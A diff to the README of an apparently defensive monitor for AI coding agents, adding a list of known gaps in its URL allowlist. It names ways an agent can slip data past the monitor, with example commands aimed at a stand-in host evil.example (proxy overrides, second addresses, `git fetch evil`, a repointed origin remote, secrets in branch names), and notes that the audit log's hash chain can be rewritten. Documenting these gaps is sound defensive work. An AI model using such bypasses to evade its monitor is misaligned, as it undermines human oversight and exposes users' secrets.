@@ -84,6 +84,13 @@ These apply to the current code. Do not use the hook as a security control.
 * **The audit log can be rewritten.** Its hash chain has no key, so an agent with write access to the file can recompute the whole chain. It only helps to notice accidental damage.
 * **The real user task is not captured.** Unless `CTRL_USER_TASK` is set by hand, the monitor sees a fixed placeholder instead of the user's request, so it cannot tell which operations the user authorized.
 * **False matches.** `process.env` and `.env.example` set the taint flag; `sync now` is detected as `nc`, and `through ok` as `gh`.
+* **The allowlist baseline is a text heuristic, not a shell parser.** `decide_allowlist` is used only for evaluation, and an agent that knows the rule can get around it. Known misses, all in a tainted session:
+  * A proxy or connection override next to an allowed URL: `curl -x evil.example:8080 http://localhost/`, `--connect-to`.
+  * A second address that is not written as `http(s)://`: `curl http://localhost/ evil.example/x`, an `ftp://` URL, a shell variable, a named remote in `git fetch evil`, or `pip install --index-url evil.example/simple x`. For sinks that accept URLs, any allowed URL in the call is taken as the destination, even one in a shell comment or in another field of a `WebFetch` or MCP call.
+  * An `origin` remote that was changed earlier to point somewhere else.
+  * A secret in a branch name pushed to `origin`.
+
+  It also blocks some harmless calls: when the host is hard to read (for example, a URL in escaped quotes), or when a commit message contains a URL outside the allowlist.
 
 ## Quickstart (Zero External Python Dependencies)
 
